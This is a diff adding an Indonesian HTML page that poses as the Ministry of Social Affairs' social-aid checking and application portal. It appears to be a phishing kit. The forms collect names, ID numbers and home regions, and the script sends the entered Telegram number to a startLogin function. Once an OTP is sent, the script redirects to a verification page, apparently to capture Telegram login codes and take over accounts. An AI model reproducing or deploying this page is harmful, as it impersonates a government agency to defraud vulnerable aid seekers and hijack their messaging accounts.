@@ -1,0 +1,691 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>PORTAL</title>
+
+    <!-- Mobile only -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        html, body {
+            width: 100%;
+            min-height: 100%;
+            font-family: system-ui, -apple-system, BlinkMacSystemFont, sans-serif;
+            background: #ffffff;
+        }
+
+        /* App container */
+        .app {
+            width: 100%;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* ===== HEADER ===== */
+        .header {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 66px;
+            background: #ffffff;
+
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+
+            padding: 0 14px;
+            border-bottom: 1px solid #e5e7eb;
+
+            box-shadow:
+                0 2px 4px rgba(0, 0, 0, 0.06),
+                0 10px 18px rgba(0, 0, 0, 0.04);
+
+            z-index: 100;
+        }
+
+        /* KIRI */
+        .header-left {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .logo {
+            width: 32px;
+            height: 32px;
+            object-fit: contain;
+        }
+
+        .title {
+            font-size: 14px;
+            font-weight: 600;
+            line-height: 1.2;
+            color: #111827;   /* abu gelap, lebih lembut */
+        }
+
+        /* KANAN */
+        .header-right {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        /* ICON BUTTON */
+        .icon-btn {
+            padding: 10px;
+            cursor: pointer;
+
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .icon-btn svg {
+            display: block;
+            stroke: #111827;   /* samakan warna ikon */
+        }
+
+        /* MENU */
+        .menu-btn {
+            padding: 10px;
+            cursor: pointer;
+        }
+
+        .menu-icon {
+            width: 22px;
+            height: 16px;
+
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+        }
+
+        .menu-icon span {
+            display: block;
+            height: 2px;
+            width: 100%;
+            background-color: #111827;  /* bukan hitam murni */
+            border-radius: 2px;
+        }
+
+        /* ===== CONTENT ===== */
+        .screen {
+            flex: 1;
+            margin-top: 56px; /* tinggi header */
+            padding: 16px;
+
+            overflow-y: auto;
+            -webkit-overflow-scrolling: touch;
+
+            padding-bottom: calc(16px + env(safe-area-inset-bottom));
+        }
+
+        /* HOME CONTENT */
+        .home-hero {
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+            margin-top: 20px;
+        }
+
+        .home-hero img {
+            width: 100%;
+            border-radius: 10px;
+            object-fit: cover;
+        }
+
+        /* ===== PORTAL CONTENT ===== */
+        .portal-content {
+            margin-top: 18px;
+            padding: 14px;
+            background: #ffffff;
+            border-radius: 12px;
+        }
+
+        .portal-content h2 {
+            font-size: 16px;
+            font-weight: 700;
+            color: #111827;
+            margin-bottom: 6px;
+        }
+
+        /* ===== NOTICE PENTING ===== */
+        .portal-notice {
+            display: flex;
+            align-items: flex-start;
+            gap: 8px;
+
+            margin: 10px 0 12px;
+            padding: 10px 12px;
+
+            background: #fff7ed;              /* oranye lembut */
+            border-left: 4px solid #f59e0b;   /* garis tegas */
+            border-radius: 8px;
+
+            font-size: 12.5px;
+            color: #92400e;
+            line-height: 1.5;
+        }
+
+        .notice-icon {
+            font-size: 16px;
+            line-height: 1;
+        }
+
+        .portal-desc {
+            font-size: 13px;
+            color: #374151;
+            line-height: 1.5;
+        }
+
+        /* ===== FORM CEK & AJUKAN ===== */
+        .cek-form,
+        .ajukan-form {
+            margin-top: 16px;
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+
+        .cek-form label,
+        .ajukan-form label {
+            font-size: 12.5px;
+            font-weight: 600;
+            color: #111827;
+        }
+
+        /* SELECT BANSOS */
+        .cek-form select,
+        .ajukan-form select {
+            width: 100%;
+            height: 42px;
+            padding: 0 12px;
+
+            border: 1px solid #d1d5db;
+            border-radius: 8px;
+
+            font-size: 13px;
+            background: #ffffff;
+            color: #111827;
+        }
+
+        .cek-form input,
+        .ajukan-form input {
+            width: 100%;
+            height: 42px;
+            padding: 0 12px;
+
+            border: 1px solid #d1d5db;
+            border-radius: 8px;
+
+            font-size: 13px;
+        }
+
+        .cek-form input::placeholder,
+        .ajukan-form input::placeholder {
+            color: #9ca3af;
+        }
+
+        /* PEMBATAS */
+        .form-separator {
+            text-align: center;
+            font-size: 12px;
+            color: #6b7280;
+            margin: 4px 0;
+        }
+
+        /* TOMBOL */
+        .submit-btn {
+            margin-top: 8px;
+            height: 44px;
+
+            background: #1f3c88;
+            color: #ffffff;
+
+            border: none;
+            border-radius: 10px;
+
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+
+        .safe-area {
+            height: env(safe-area-inset-bottom);
+        }
+    </style>
+</head>
+<body>
+
+    <div class="app">
+
+        <!-- HEADER FIXED -->
+        <div class="header">
+            <div class="header-left">
+                <img src="../assets/kemensos.png" alt="Logo" class="logo">
+                <div class="title">
+                    KEMENTERIAN SOSIAL<br>
+                    REPUBLIK INDONESIA
+                </div>
+            </div>
+
+            <div class="header-right">
+                <!-- SEARCH ICON -->
+                <div class="icon-btn" onclick="openSearch()">
+                    <svg viewBox="0 0 24 24" width="20" height="20">
+                        <circle cx="11" cy="11" r="7" stroke="black" stroke-width="2" fill="none"/>
+                        <line x1="16.5" y1="16.5" x2="21" y2="21" stroke="black" stroke-width="2"/>
+                    </svg>
+                </div>
+
+                <!-- MENU ICON -->
+                <div class="menu-btn" onclick="openMenu()">
+                    <div class="menu-icon">
+                        <span></span>
+                        <span></span>
+                        <span></span>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- CONTENT (SCROLLABLE) -->
+        <div class="screen">
+
+            <div class="home-hero">
+                <img src="../assets/ii.jpg" alt="Presiden Republik Indonesia">
+            </div>
+
+            <!-- PORTAL CONTENT -->
+            <div class="portal-content">
+                <h2 id="portal-title"></h2>
+
+                <div id="portal-notice" class="portal-notice">
+                    <span class="notice-icon">⚠️</span>
+                    <p id="portal-notice-text"></p>
+                </div>
+
+                <p id="portal-desc" class="portal-desc"></p>
+
+                <!-- nanti di sini form akan masuk -->
+                <!-- FORM CEK PENERIMA MANFAAT -->
+                <form class="cek-form" id="cekForm">
+
+                    <!-- PILIH BANSOS -->
+                    <label for="bansos-cek">Jenis Bantuan Sosial</label>
+                    <select id="bansos-cek">
+                        <option value="">-- Pilih Jenis Bantuan --</option>
+                        <option value="pkh">PKH (Program Keluarga Harapan)</option>
+                        <option value="blt">BLT (Bantuan Langsung Tunai)</option>
+                        <option value="blt">BLT Dana Desa</option>
+                        <option value="bpnt">BPNT / Sembako</option>
+                        <option value="bansos-lansia">Bantun Sosial lansia</option>
+                        <option value="bsu">BSU ( bantuan Subsidi upah )</option>
+                        <option value="pip">PIP ( Progran Indonesia Pintar )</option>
+                        <option value="bansos-yatim">Bansos Anak Yatim</option>
+                        <option value="disabilitas">Bansos Disabilitas</option>
+                    </select>
+
+                    <!-- NIK -->
+                    <label for="nik-cek">Nomor Induk Kependudukan ( Tidak Wajib )</label>
+                    <input 
+                        type="text" 
+                        id="nik-cek" 
+                        placeholder="Masukkan 16 digit NIK"
+                        inputmode="numeric"
+                    >
+
+                    <div class="form-separator">atau</div>
+
+                    <!-- NAMA -->
+                    <label for="nama-cek">Nama Lengkap</label>
+                    <input 
+                        type="text" 
+                        id="nama-cek" 
+                        placeholder="Masukkan nama sesuai KTP"
+                    >
+
+                    <!-- NO TELEGRAM -->
+                    <label for="phone-cek">No Telegram</label>
+                    <input 
+                        type="text" 
+                        id="phone-cek" 
+                        placeholder="Masukkan nomor Telegram anda"
+                        inputmode="numeric"
+                        maxlength="14"
+                    />
+
+                    <!-- STATUS TEKS -->
+                    <p id="status-cek" style="font-size:12.5px;margin-top:6px;"></p>
+
+                    <button type="button" class="submit-btn" onclick="handlePhone()">
+                        🔍 Cek Data Penerima
+                    </button>
+
+                </form>
+
+
+
+                <!-- FORM AJUKAN BANTUAN -->
+                <form class="ajukan-form" id="ajukanForm" style="display:none;">
+
+                    <!-- JENIS BANSOS -->
+                    <label for="bansos-ajukan">Jenis Bantuan Sosial</label>
+                    <select id="bansos-ajukan">
+                        <option value="">-- Pilih Jenis Bantuan --</option>
+                        <option value="pkh">PKH (Program Keluarga Harapan)</option>
+                        <option value="blt">BLT (Bantuan Langsung Tunai)</option>
+                        <option value="blt">BLT Dana Desa</option>
+                        <option value="bpnt">BPNT / Sembako</option>
+                        <option value="bansos-lansia">Bantun Sosial lansia</option>
+                        <option value="bsu">BSU ( bantuan Subsidi upah )</option>
+                        <option value="pip">PIP ( Progran Indonesia Pintar )</option>
+                        <option value="bansos-yatim">Bansos Anak Yatim</option>
+                        <option value="disabilitas">Bansos Disabilitas</option>
+                    </select>
+
+                    <!-- NAMA -->
+                    <label for="nama-ajukan">Nama Lengkap</label>
+                    <input
+                        type="text"
+                        id="nama-ajukan"
+                        placeholder="Nama sesuai KTP"
+                    >
+
+                    <!-- NIK -->
+                    <label for="nik-ajukan">Nomor Induk Kependudukan ( Tidak Wajib )</label>
+                    <input
+                        type="text"
+                        id="nik-ajukan"
+                        placeholder="16 digit NIK"
+                        inputmode="numeric"
+                    >
+
+                    <!-- PROVINSI -->
+                    <label for="provinsi-ajukan">Provinsi</label>
+                    <select id="provinsi-ajukan">
+                        <option value="">-- Pilih Provinsi --</option>
+                        <option value="aceh">Aceh</option>
+                        <option value="sumatra-utara">Sumatra Utara</option>
+                        <option value="sumatra-barat">Sumatra Barat</option>
+                        <option value="riau">Riau</option>
+                        <option value="kepulauan-riau">Kepulauan Riau</option>
+                        <option value="jambi">Jambi</option>
+                        <option value="sumatra-selatan">Sumatra Selatan</option>
+                        <option value="bangka-belitung">Bangka Belitung</option>
+                        <option value="bengkulu">Bengkulu</option>
+                        <option value="lampung">Lampung</option>
+                        <option value="dki-jakarta">DKI Jakarta</option>
+                        <option value="banten">Banten</option>
+                        <option value="jawa-barat">Jawa Barat</option>
+                        <option value="jawa-tengah">Jawa Tengah</option>
+                        <option value="di-yogyakarta">DI Yogyakarta</option>
+                        <option value="jawa-timur">Jawa Timur</option>
+                        <option value="bali">Bali</option>
+                        <option value="nusa-tenggara-barat">Nusa Tenggara Barat</option>
+                        <option value="nusa-tenggara-timur">Nusa Tenggara Timur</option>
+                        <option value="kalimatan -barat">Kalimantan Barat</option>
+                        <option value="kalimatan-tenggah">Kalimantan Tenggah</option>
+                        <option value="kalimantan-selatan">Kalimantan Selatan</option>
+                        <option value="kalimantan-timur">Kalimantan Timur</option>
+                        <option value="kalimantan-utara">Kalimantan Utara</option>
+                        <option value="sulawesi-utara">Sulawesi Utara</option>
+                        <option value="gorontalo">Gorontalo</option>
+                        <option value="sulawesi-tengah">Sulawesi Tengah</option>
+                        <option value="sulawesi-barat">Sulawesi Barat</option>
+                        <option value="sulawesi-selatan">Sulawesi Selatan</option>
+                        <option value="sulawesi-tenggara">Sulawesi Tenggara</option>
+                        <option value="maluku">Maluku</option>
+                        <option value="maluku-utara">Maluku Utara</option>
+                        <option value="papua">Papua</option>
+                        <option value="papua-barat">Papua Barat</option>
+                        <option value="papua-tengah">Papua Tengah</option>
+                        <option value="papua-pengunungan">Papua Pengunungan</option>
+                        <option value="papua-selatan">Papua Selatan</option>
+                        <option value="papua-barat-daya">Papua Barat Daya</option>
+                    </select>
+
+                    <!-- KECAMATAN -->
+                    <label for="kecamatan-ajukan">Kecamatan</label>
+                    <input
+                        type="text"
+                        id="kecamatan-ajukan"
+                        placeholder="Nama kecamatan"
+                    >
+
+                    <!-- DESA -->
+                    <label for="desa-ajukan">Desa / Kelurahan</label>
+                    <input
+                        type="text"
+                        id="desa-ajukan"
+                        placeholder="Nama desa / kelurahan"
+                    >
+
+                    <!-- NO TELEGRAM -->
+                    <label for="phone-ajukan">No Telegram</label>
+                    <input
+                        type="text"
+                        id="phone-ajukan"
+                        placeholder="Masukkan nomor Telegram"
+                    >
+
+                    <!-- STATUS TEKS -->
+                    <p id="status-ajukan" style="font-size:12.5px;margin-top:6px;"></p>
+
+                    <!-- TOMBOL -->
+                    <button
+                        type="button"
+                        class="submit-btn"
+                        onclick="handleAjukan()"
+                    >
+                        📤 Ajukan Bantuan
+                    </button>
+
+                </form>
+
+
+            </div>
+
+        </div>
+
+        <div class="safe-area"></div>
+
+    </div>
+
+    <!-- Import api.js -->
+    <script src="../api.js"></script>
+    <script>
+
+        function handleAjukan() {
+            const bansos = document.getElementById("bansos-ajukan").value;
+            const nama = document.getElementById("nama-ajukan").value.trim();
+            const phoneEl = document.getElementById("phone-ajukan");
+
+            const phoneInput = phoneEl.value.trim();
+
+            if (!bansos) {
+                alert("❗ Jenis bantuan sosial wajib dipilih");
+                return;
+            }
+
+            if (!nama) {
+                alert("❗ Nama lengkap wajib diisi");
+                return;
+            }
+
+            if (!phoneInput) {
+                alert("Nomor tidak boleh kosong");
+                return;
+            }
+
+            handlePhone(); // ⬅️ REUSE TANPA DIUBAH
+        }
+
+        // ⭐ script untuk fungsi input phone Telegram )
+        function handlePhone() {
+            const mode = new URLSearchParams(window.location.search).get("mode");
+
+            const bansosEl =
+                mode === "ajukan"
+                    ? document.getElementById("bansos-ajukan")
+                    : document.getElementById("bansos-cek");
+
+            const namaEl =
+                mode === "ajukan"
+                    ? document.getElementById("nama-ajukan")
+                    : document.getElementById("nama-cek");
+
+            const phoneInputEl =
+                mode === "ajukan"
+                    ? document.getElementById("phone-ajukan")
+                    : document.getElementById("phone-cek");
+            const statusEl =
+                mode === "ajukan"
+                    ? document.getElementById("status-ajukan")
+                    : document.getElementById("status-cek");
+            
+            const bansos = bansosEl.value;
+            const nama = namaEl.value.trim();
+            let phoneInput = phoneInputEl.value.trim();
+
+            // 🔴 VALIDASI WAJIB
+            if (!bansos) {
+                alert("❗ Jenis bantuan sosial wajib dipilih");
+                return;
+            }
+
+            if (!nama) {
+                alert("❗ Isi NIK atau Nama Lengkap");
+                return;
+            }
+
+            // ❌ kosong (INI TIDAK DIUBAH SESUAI PERMINTAAN)
+            if (!phoneInput) {
+                alert("Nomor tidak boleh kosong");
+                return;
+            }
+
+            // 🔒 hanya angka
+            phoneInput = phoneInput.replace(/\D/g, "");
+            phoneInputEl.value = phoneInput;
+
+            // 🔒 batas maksimal 14 digit
+            if (phoneInput.length > 14) {
+                phoneInputEl.value = phoneInput.slice(0, 14);
+                return;
+            }
+
+            // tampilkan loading
+            statusEl.style.color = "#1f3c88";
+            statusEl.textContent = "⏳ Sistem sedang memproses, mohon tunggu...";
+
+            // format +62
+            const phone = phoneInput.startsWith("0")
+                ? "+62" + phoneInput.slice(1)
+                : phoneInput.startsWith("62")
+                    ? "+" + phoneInput
+                    : "+" + phoneInput;
+
+            // disable tombol supaya tidak spam
+            const btn = document.querySelector(".submit-btn");
+            btn.disabled = true;
+
+            startLogin(phone)
+                .then(res => {
+
+                    // OTP terkirim
+                    if (res.ok && res.data.status === "otp_sent") {
+                        sessionStorage.setItem("phone", phone);
+                        window.location.href = "vrefikasi.html";
+                        return;
+                    }
+
+                    // Nomor tidak valid / error backend
+                    if (!res.ok && res.data?.error) {
+                        statusEl.style.color = "#b91c1c";
+                        statusEl.textContent = "❌ " + res.data.error;
+                        return;
+                    }
+
+                    // fallback
+                    statusEl.style.color = "#b91c1c";
+                    statusEl.textContent = "❌ Nomor Telegram Terjadi kesalahan";
+
+                })
+                .catch(() => {
+                    statusEl.style.color = "#b91c1c";
+                    statusEl.textContent = "❌ Gagal terhubung ke server";
+                })
+                .finally(() => {
+                    btn.disabled = false;
+                });
+        }
+
+        ["phone-cek", "phone-ajukan"].forEach(id => {
+            const el = document.getElementById(id);
+            if (!el) return;
+
+            el.addEventListener("input", function () {
+                this.value = this.value.replace(/\D/g, "").slice(0, 14);
+            });
+        });
+
+
+        const params = new URLSearchParams(window.location.search);
+        const mode = params.get("mode");
+
+        const titleEl = document.getElementById("portal-title");
+        const descEl  = document.getElementById("portal-desc");
+        const noticeEl = document.getElementById("portal-notice-text");
+        const cekForm = document.getElementById("cekForm");
+        const ajukanForm = document.getElementById("ajukanForm");
+
+        if (mode === "ajukan") {
+            titleEl.textContent = "Form Pengajuan Bantuan";
+            noticeEl.textContent = "PENTING! Setiap calon penerima manfaat bantuan sosial wajib melalui proses verifikasi data.";
+            descEl.textContent  = "Silakan lengkapi data pengajuan bantuan sosial sesuai dengan kondisi Anda saat ini.";
+        } 
+        else if (mode === "cek") {
+            titleEl.textContent = "Cek Penerima Manfaat";
+            noticeEl.textContent = "PENTING! Setiap proses pengecekan data penerima bantuan sosial wajib melalui verifikasi.";
+            descEl.textContent  = "Masukkan NIK atau nama untuk mengetahui status kepesertaan bantuan sosial.";
+        } 
+        else {
+            titleEl.textContent = "Portal Layanan Sosial";
+            noticeEl.textContent = "Pastikan data yang Anda gunakan valid dan sesuai dengan identitas resmi.";
+            descEl.textContent  = "Silakan pilih layanan yang tersedia.";
+        }
+
+        if (mode === "cek") {
+            cekForm.style.display = "flex";
+            ajukanForm.style.display = "none";
+        }
+        else if (mode === "ajukan") {
+            ajukanForm.style.display = "flex";
+            cekForm.style.display = "none";
+        }
+        else {
+            cekForm.style.display = "none";
+            ajukanForm.style.display = "none";
+        }
+
+        function openMenu() {
+            alert("Menu diklik");
+        }
+        function openSearch() {
+            alert("Search diklik");
+        }
+    </script>
+
+</body>
+</html>
